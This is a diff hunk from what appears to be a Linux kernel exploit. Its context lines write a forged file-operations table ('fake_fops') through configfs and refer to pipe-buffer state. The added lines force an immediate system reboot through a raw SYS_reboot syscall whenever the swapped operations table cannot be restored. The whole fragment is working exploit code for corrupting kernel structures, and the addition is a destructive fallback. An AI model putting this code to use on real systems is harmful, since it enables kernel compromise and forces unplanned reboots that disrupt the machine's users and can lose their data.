@@ -1563,6 +1563,11 @@ fail:
     uint64_t null_owner_fail = 0;
     cfi_owner_ret = configfs_write_once(
         fd, fake_fops, &null_owner_fail, sizeof(null_owner_fail));
+    if (!(pipebuf_page_base && pipebuf_pipe_idx >= 0)) {
+      pr_error("fops swap cannot be restored; rebooting to clear kernel state\n");
+      sync();
+      syscall(SYS_reboot, 0xfee1dead, 672274793, 0x01234567, NULL);
+    }
   }
   SYSCHK(close(fd));
   return 0;
